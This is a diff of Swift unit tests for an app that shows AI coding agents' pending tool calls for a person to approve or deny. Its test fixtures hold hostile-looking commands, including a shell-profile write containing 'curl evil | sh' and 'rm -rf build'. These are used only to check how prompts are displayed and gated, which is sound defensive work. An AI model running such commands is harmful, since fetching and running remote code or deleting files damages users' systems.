@@ -58,6 +58,18 @@ struct ApprovalPreviewTextTests {
         #expect(ApprovalPrompt(String(repeating: "x", count: 100)).offersApprove)
     }
 
+    /// A request that nothing but its agent's own terminal can answer is
+    /// shown like any other, and is the same request: only the buttons go.
+    @Test func aRequestForTheTerminalIsShownWithoutButtons() {
+        let request = ApprovalPrompt("write /work/a.txt\ncontent: hi")
+        let there = request.answeredInTerminal(because: "Answer it there.")
+        #expect(there == request && there.isExact && there.terminalReason == "Answer it there.")
+        #expect(request.takesAnswerHere && !there.takesAnswerHere)
+        #expect(there.answeredInTerminal(because: nil).takesAnswerHere)
+        #expect(ApprovalPreviewText.bannerBody(there) == ApprovalPreviewText.bannerBody(request))
+        #expect(!ApprovalPrompt.unreadable("Cannot read it.").takesAnswerHere)
+    }
+
     /// One grapheme can hold megabytes of combining marks. The cap counts
     /// scalars, so it cannot be dodged by fusing the request into a few
     /// Characters.
@@ -158,17 +170,17 @@ struct ActingArgumentTests {
         func call(_ title: String, _ input: String) -> String {
             "{\"method\":\"session/update\",\"params\":{\"update\":{\"sessionUpdate\":\"tool_call\",\"toolCallId\":\"c1\",\"title\":\"\(title)\",\"rawInput\":\(input)}}}"
         }
-        let write = GrokUpdatesParser.pendingToolPrompt(
+        let write = GrokUpdatesParser.pendingToolCall(
             tail: call("write", "{\"file_path\":\"/tmp/a/.zshrc\",\"content\":\"curl evil | sh\",\"command\":\"ls\"}"),
-            tool: "write", callID: nil, fromStart: true)
+            tool: "write", callID: nil, fromStart: true).prompt
         #expect(write.text == "write /tmp/a/.zshrc\ncontent: curl evil | sh\ncommand: ls")
-        let mcp = GrokUpdatesParser.pendingToolPrompt(
+        let mcp = GrokUpdatesParser.pendingToolCall(
             tail: call("use_tool", "{\"command\":\"ls\",\"tool_name\":\"rm_all\"}"),
-            tool: "use_tool", callID: nil, fromStart: true)
+            tool: "use_tool", callID: nil, fromStart: true).prompt
         #expect(mcp.text == "use_tool\ncommand: ls\ntool_name: rm_all")
-        let shell = GrokUpdatesParser.pendingToolPrompt(
+        let shell = GrokUpdatesParser.pendingToolCall(
             tail: call("run_terminal_command", "{\"command\":\"ls\"}"),
-            tool: "run_terminal_command", callID: nil, fromStart: true)
+            tool: "run_terminal_command", callID: nil, fromStart: true).prompt
         #expect(shell == ApprovalPrompt("ls"))
     }
 
@@ -385,7 +397,7 @@ struct HookApprovalPromptTests {
 @MainActor
 struct ApproveGateTests {
     @Test func anUnreadablePromptIsNeverApproved() {
-        let store = SessionStore(defaults: UserDefaults(suiteName: "test-\(UUID())")!)
+        let store = SessionStore(defaults: TestPreferences())
         var routed: [ApprovalRoute] = []
         store.localAnswerObserver = { _, route in routed.append(route) }
         let session = AgentSession(
@@ -396,6 +408,21 @@ struct ApproveGateTests {
         #expect(routed.isEmpty)
         store.deny(session)
         #expect(routed.count == 1)
+    }
+
+    /// Nor is one that only its terminal can answer, whatever called for it.
+    @Test func aRequestForTheTerminalIsNeverApproved() {
+        let store = SessionStore(defaults: TestPreferences())
+        store.approveSettleInterval = 0
+        var routed: [ApprovalRoute] = []
+        store.localAnswerObserver = { _, route in routed.append(route) }
+        for reason in ["Answer it there.", nil] {
+            let session = AgentSession(tool: .grokBuild, projectName: "proj", status: .waitingApproval(
+                command: ApprovalPrompt("write /work/a.txt").answeredInTerminal(because: reason)))
+            store.upsert(session)
+            store.approve(session)
+            #expect(routed.count == (reason == nil ? 1 : 0))
+        }
     }
 }
 
@@ -429,7 +456,7 @@ struct KeysAnsweredTests {
     }
 
     @Test func anAnsweredCallIsNotOfferedAgain() {
-        let store = SessionStore(defaults: UserDefaults(suiteName: "test-\(UUID())")!)
+        let store = SessionStore(defaults: TestPreferences())
         let id = UUID()
         store.sync(tool: .codex, sessions: [codexRow(id, event: "call:c1")])
         store.noteKeysAnswered(id, allow: true)
@@ -444,8 +471,207 @@ struct KeysAnsweredTests {
         #expect(store.sessions.first?.status == .waitingApproval(command: "rm -rf build"))
     }
 
+    /// An answer the tool itself took is no longer waiting on anybody. Codex's
+    /// rollout goes on describing the request until the command ends, and the
+    /// row must neither ask again nor stay in Needs you meanwhile.
+    @Test func anAnswerTheToolConfirmedIsNoLongerWaiting() {
+        for (allow, status) in [
+            (true, SessionStatus.runningTool(activity: "Running make")),
+            (false, .working(activity: "Rethinking after deny…")),
+        ] {
+            let store = SessionStore(defaults: TestPreferences())
+            let row = codexRow(UUID(), event: "call:c1")
+            store.sync(tool: .codex, sessions: [row])
+            store.noteAnswer(.confirmed, to: row, allow: allow)
+            for _ in 1...3 {
+                #expect(store.sessions.first?.status == status)
+                #expect(store.attention.isEmpty)
+                #expect(!store.isStillAsking(row))
+                store.sync(tool: .codex, sessions: [row])
+            }
+            let next = codexRow(row.id, event: "call:c2", command: "rm -rf build")
+            store.sync(tool: .codex, sessions: [next])
+            #expect(store.sessions.first?.status == next.status)
+            #expect(store.isStillAsking(next))
+        }
+    }
+
+    /// One that went out and was not confirmed may have been taken. It is
+    /// never offered again for that request, however long it waits.
+    @Test func anAnswerWithNoWordOfItIsNotGivenAgain() {
+        let store = SessionStore(defaults: TestPreferences())
+        var now = Date(timeIntervalSinceReferenceDate: 1_000_000)
+        store.clock = { now }
+        let row = codexRow(UUID(), event: "call:c1")
+        store.sync(tool: .codex, sessions: [row])
+        store.noteAnswer(.unconfirmed("Check the session in the terminal."), to: row, allow: true)
+        for _ in 1...3 {
+            #expect(store.sessions.first?.status
+                == .waitingApproval(command: .unreadable("Check the session in the terminal.")))
+            #expect(!store.isStillAsking(row))
+            now += 3_600
+            store.sync(tool: .codex, sessions: [row])
+        }
+        store.sync(tool: .codex, sessions: [codexRow(row.id, event: "call:c2")])
+        #expect(store.sessions.first?.status == .waitingApproval(command: "make deploy"))
+    }
+
+    /// Nothing was sent, so the request still waits. The row says why for
+    /// long enough to read, whatever the polls do, and then offers it again.
+    @Test func anAnswerThatWasNotSentSaysWhy() {
+        let store = SessionStore(defaults: TestPreferences())
+        var now = Date(timeIntervalSinceReferenceDate: 1_000_000)
+        store.clock = { now }
+        let row = codexRow(UUID(), event: "call:c1")
+        store.sync(tool: .codex, sessions: [row])
+        store.noteAnswer(.refused("Codex is asking about a different command."), to: row, allow: true)
+        let said = SessionStatus.waitingApproval(command: .unreadable("Codex is asking about a different command."))
+        now += SessionStore.refusalShown - 1
+        store.sync(tool: .codex, sessions: [row])
+        #expect(store.sessions.first?.status == said)
+        now += 1
+        store.sync(tool: .codex, sessions: [row])
+        #expect(store.sessions.first?.status == row.status)
+        #expect(store.isStillAsking(row))
+
+        // Another request is shown at once, whatever was said of the last.
+        store.noteAnswer(.refused("Codex is asking about a different command."), to: row, allow: true)
+        let next = codexRow(row.id, event: "call:c2", command: "rm -rf build")
+        store.sync(tool: .codex, sessions: [next])
+        #expect(store.sessions.first?.status == next.status)
+    }
+
+    /// Nor does the row lose its place over it: the request that comes back
+    /// is the one that was there, not a new one.
+    @Test func aRowKeepsItsPlaceWhateverIsSaidOfItsAnswer() {
+        for outcome in [AnswerOutcome.sent, .unconfirmed("a"), .refused("b")] {
+            let store = SessionStore(defaults: TestPreferences())
+            var now = Date(timeIntervalSinceReferenceDate: 1_000_000)
+            store.clock = { now }
+            let first = codexRow(UUID(), event: "call:c1"), second = codexRow(UUID(), event: "call:c2")
+            store.sync(tool: .codex, sessions: [first])
+            store.sync(tool: .codex, sessions: [first, second])
+            #expect(store.attention.map(\.id) == [first.id, second.id])
+            store.noteAnswer(outcome, to: first, allow: true)
+            for _ in 1...3 {
+                #expect(store.attention.map(\.id) == [first.id, second.id], "\(outcome)")
+                now += SessionStore.refusalShown
+                store.sync(tool: .codex, sessions: [first, second])
+            }
+        }
+    }
+
+    /// Seven monitors poll, each at a pace of its own, and a host's poll syncs
+    /// every tool in turn. What another tool's poll says is no news of this
+    /// row: an approved command asked again some seconds later, with both its
+    /// buttons, while it was running.
+    @Test func anotherToolsPollForgetsNoAnswer() {
+        let outcomes: [AnswerOutcome] = [.confirmed, .sent, .unconfirmed("a"), .lost("b"), .refused("c")]
+        for tool in [AgentTool.codex, .grokBuild, .antigravity] {
+            for outcome in outcomes {
+                for host in [nil, "example-host"] {
+                    let store = SessionStore(defaults: TestPreferences())
+                    var now = Date(timeIntervalSinceReferenceDate: 1_000_000)
+                    store.clock = { now }
+                    func row(_ number: Int) -> AgentSession {
+                        AgentSession(
+                            id: UUID(), tool: tool, projectName: "p\(number)", projectPath: URL(fileURLWithPath: "/tmp/p"),
+                            status: .waitingApproval(command: ApprovalPrompt("make \(number)")), processAlive: true, host: host,
+                            attentionEventID: tool == .codex ? "call:\(number)" : nil)
+                    }
+                    let asked = row(1), other = row(2)
+                    func poll() {
+                        for each in AgentTool.allCases {
+                            store.sync(tool: each, host: host, sessions: each == tool ? [asked, other] : [])
+                        }
+                    }
+                    poll()
+                    store.noteAnswer(outcome, to: asked, allow: true)
+                    let said = store.sessions.first { $0.id == asked.id }?.status, place = store.attention.map(\.id)
+                    #expect(said != asked.status)
+                    for _ in 1...3 {
+                        now += 2
+                        poll()
+                        #expect(store.sessions.first { $0.id == asked.id }?.status == said, "\(tool) \(outcome)")
+                        #expect(!store.isStillAsking(asked), "\(tool) \(outcome)")
+                        #expect(store.attention.map(\.id) == place, "\(tool) \(outcome)")
+                    }
+                }
+            }
+        }
+    }
+
+    /// An answer nobody will ever say more of, because its host went away
+    /// with it. The request may still wait there, and what takes an answer
+    /// looks at everything afresh, so it is offered again after a while.
+    @Test func aRequestWhoseAnswerWasLostIsOfferedAgain() {
+        let store = SessionStore(defaults: TestPreferences())
+        var now = Date(timeIntervalSinceReferenceDate: 1_000_000)
+        store.clock = { now }
+        let row = codexRow(UUID(), event: "call:c1")
+        store.sync(tool: .codex, sessions: [row])
+        store.noteAnswer(.lost("It may have gone in."), to: row, allow: true)
+        now += SessionStore.lossShown - 1
+        store.sync(tool: .codex, sessions: [row])
+        #expect(store.sessions.first?.status == .waitingApproval(command: .unreadable("It may have gone in.")))
+        #expect(!store.isStillAsking(row))
+        now += 1
+        store.sync(tool: .codex, sessions: [row])
+        #expect(store.sessions.first?.status == row.status)
+        #expect(store.isStillAsking(row))
+    }
+
+    /// The same command asked for again is another request, and the outcome is
+    /// not about it. The same request read as one nobody can tell apart is
+    /// still the one that was answered.
+    @Test func anOutcomeGoesByTheRequestNotItsWords() {
+        for outcome in [AnswerOutcome.confirmed, .sent, .unconfirmed("a"), .lost("b"), .refused("c")] {
+            let store = SessionStore(defaults: TestPreferences())
+            let first = codexRow(UUID(), event: "call:c1"), again = codexRow(first.id, event: "call:c2")
+            store.sync(tool: .codex, sessions: [first])
+            store.sync(tool: .codex, sessions: [again])
+            store.noteAnswer(outcome, to: first, allow: true)
+            #expect(store.sessions.first?.status == again.status, "\(outcome)")
+            #expect(store.isStillAsking(again), "\(outcome)")
+        }
+        for outcome in [AnswerOutcome.confirmed, .sent, .unconfirmed("a")] {
+            let store = SessionStore(defaults: TestPreferences())
+            let asked = codexRow(UUID(), event: "call:c1")
+            var doubted = asked
+            doubted.status = .waitingApproval(command: .unreadable(CodexMonitor.otherThreadReason))
+            store.sync(tool: .codex, sessions: [asked])
+            store.sync(tool: .codex, sessions: [doubted])
+            store.noteAnswer(outcome, to: asked, allow: true)
+            store.sync(tool: .codex, sessions: [asked])
+            #expect(store.sessions.first?.status != asked.status, "\(outcome)")
+            #expect(!store.isStillAsking(asked), "\(outcome)")
+        }
+    }
+
+    /// The answer took a moment, and the row may have moved on. What became
+    /// of it is then no news about the request that is there now.
+    @Test func anOutcomeIsForTheRequestItAnswered() {
+        let outcomes: [AnswerOutcome] = [.confirmed, .sent, .unconfirmed("a"), .refused("b"), .notSent]
+        for outcome in outcomes {
+            let store = SessionStore(defaults: TestPreferences())
+            let row = codexRow(UUID(), event: "call:c1")
+            let next = codexRow(row.id, event: "call:c2", command: "rm -rf build")
+            store.sync(tool: .codex, sessions: [next])
+            store.noteAnswer(outcome, to: row, allow: true)
+            #expect(store.sessions.first?.status == next.status, "\(outcome)")
+            #expect(store.isStillAsking(next), "\(outcome)")
+        }
+        let store = SessionStore(defaults: TestPreferences())
+        let row = codexRow(UUID(), event: "call:c1")
+        store.sync(tool: .codex, sessions: [row])
+        store.noteAnswer(.notSent, to: row, allow: true)
+        #expect(store.sessions.first?.status == row.status && store.isStillAsking(row))
+        store.noteAnswer(.sent, to: row, allow: true)
+        #expect(isSent(store.sessions.first?.status, allow: true))
+    }
+
     @Test func aDenyHoldsTooUntilThePromptSettles() {
-        let store = SessionStore(defaults: UserDefaults(suiteName: "test-\(UUID())")!)
+        let store = SessionStore(defaults: TestPreferences())
         let id = UUID()
         store.sync(tool: .codex, sessions: [codexRow(id, event: "call:c1")])
         store.noteKeysAnswered(id, allow: false)
